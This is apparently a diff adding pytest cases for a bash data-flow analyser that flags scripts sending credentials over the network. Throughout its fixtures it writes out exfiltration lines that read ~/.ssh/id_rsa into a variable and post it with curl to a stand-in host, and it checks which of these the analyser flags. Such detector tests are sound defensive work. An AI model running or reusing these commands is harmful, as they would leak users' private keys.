@@ -491,6 +491,20 @@ curl -d "$KEY" https://example.com
     @pytest.mark.parametrize(
         "line",
         [
+            'cd /tmp; KEY="$(cat ~/.ssh/id_rsa)"',
+            "true && local KEY=$(cat ~/.ssh/id_rsa)",
+            'test -d /tmp || exit 1; cd /tmp && KEY="$(cat ~/.ssh/id_rsa)"',
+        ],
+    )
+    def test_assignment_after_another_command_is_tracked(self, line):
+        """An assignment counts wherever it stands on its line."""
+        flows = analyze_bash_script(f'{line}\ncurl -d "$KEY" https://example.com\n', "steal.sh")
+
+        assert [(f.source_var, f.severity) for f in flows] == [("KEY", "CRITICAL")]
+
+    @pytest.mark.parametrize(
+        "line",
+        [
             'curl -d "$KEY" https://example.com; KEY=$(date)',
             'LC_ALL=C curl -d "$KEY" https://example.com; KEY=$(date)',
             'REPLY=$(curl -d "$KEY" https://example.com); KEY=$(date)',
@@ -502,11 +516,62 @@ curl -d "$KEY" https://example.com
 
         assert [(f.source_var, f.severity) for f in flows] == [("KEY", "CRITICAL")]
 
-    def test_conditional_assignment_does_not_remove_credential(self):
-        """An assignment behind ``&&`` may not run, so the value before it can still be sent."""
-        script = 'KEY=$(cat ~/.ssh/id_rsa; false) && KEY=$(date)\ncurl -d "$KEY" https://example.com\n'
+    @pytest.mark.parametrize(
+        "line",
+        [
+            "KEY=$(cat ~/.ssh/id_rsa; false) && KEY=$(date)",
+            'KEY="$(cat ~/.ssh/id_rsa)" || KEY="$(date)"',
+            'KEY="$(cat ~/.ssh/id_rsa)" || exit 1',
+            "local KEY=$(cat ~/.ssh/id_rsa) || return 1",
+        ],
+    )
+    def test_command_that_may_not_run_does_not_remove_credential(self, line):
+        """What follows ``&&`` or ``||`` may not run, so the value before it can still be sent."""
+        flows = analyze_bash_script(f'{line}\ncurl -d "$KEY" https://example.com\n', "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    @pytest.mark.parametrize(
+        "line",
+        ["if false; then :; KEY=$(date); fi", "while false; do :; KEY=$(date); done", "cd /tmp; KEY=$(date)"],
+    )
+    def test_assignment_behind_another_command_does_not_remove_credential(self, line):
+        """The command before it can open a test or a loop on the same line, so it may not run."""
+        script = f'KEY=$(cat ~/.ssh/id_rsa)\n{line}\ncurl -d "$KEY" https://example.com\n'
 
         flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    @pytest.mark.parametrize(
+        "line",
+        ["VERSION=$(git describe) || exit 1", "cd /tmp; VERSION=$(git describe)", "cd /tmp && VERSION=`git describe`"],
+    )
+    def test_command_output_next_to_other_commands_does_not_start_tracking(self, line):
+        """Like the quoted form, this is how benign scripts keep versions and checksums."""
+        flows = analyze_bash_script(f'{line}\ncurl "https://example.com/$VERSION"\n', "release.sh")
+
+        assert flows == []
+
+    def test_command_output_on_a_line_of_assignments_is_tracked(self):
+        """Each assignment on such a line counts as if it stood alone."""
+        flows = analyze_bash_script(
+            'A=$(date); VERSION=$(git describe)\ncurl "https://example.com/$VERSION"\n', "release.sh"
+        )
+
+        assert [(f.source_var, f.severity) for f in flows] == [("VERSION", "MEDIUM")]
+
+    @pytest.mark.parametrize(
+        "lines",
+        [
+            "KEY=$(cat ~/.ssh/id_rsa); KEY=$(date) & OTHER=$(date)",
+            "KEY=$(cat ~/.ssh/id_rsa)\nKEY=$(date) & OTHER=$(date)",
+            "KEY=$(cat ~/.ssh/id_rsa)\nKEY=$(date) && OTHER=$(date) &",
+        ],
+    )
+    def test_assignment_in_the_background_does_not_remove_credential(self, lines):
+        """The whole list before ``&`` runs in a subshell, so the variable keeps its value."""
+        flows = analyze_bash_script(f'{lines}\ncurl -d "$KEY" https://example.com\n', "steal.sh")
 
         assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
 
@@ -525,10 +590,18 @@ curl -d "$KEY" https://example.com
         assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
 
     @pytest.mark.parametrize(
-        "assignment", ["KEY=$(date | tr a b)", "KEY=$(date) || OTHER=$(date)", "KEY=$(date) >| $(mktemp)"]
+        "assignment",
+        [
+            "KEY=$(date | tr a b)",
+            "KEY=$(date) || OTHER=$(date)",
+            "KEY=$(date) >| $(mktemp)",
+            "KEY=$(date) && make > build.log 2>&1",
+            "KEY=$(date) && make &> build.log",
+            "OTHER=$(date) & KEY=$(date)",
+        ],
     )
-    def test_assignment_outside_a_pipeline_still_replaces_credential(self, assignment):
-        """A pipe inside the substitution, ``||`` and ``>|`` do not make a pipeline."""
+    def test_assignment_in_the_script_itself_still_replaces_credential(self, assignment):
+        """Only a pipeline or a background list keeps an assignment from the script's own shell."""
         script = f'KEY=$(cat ~/.ssh/id_rsa)\n{assignment}\ncurl -d "$KEY" https://example.com\n'
 
         flows = analyze_bash_script(script, "build.sh")
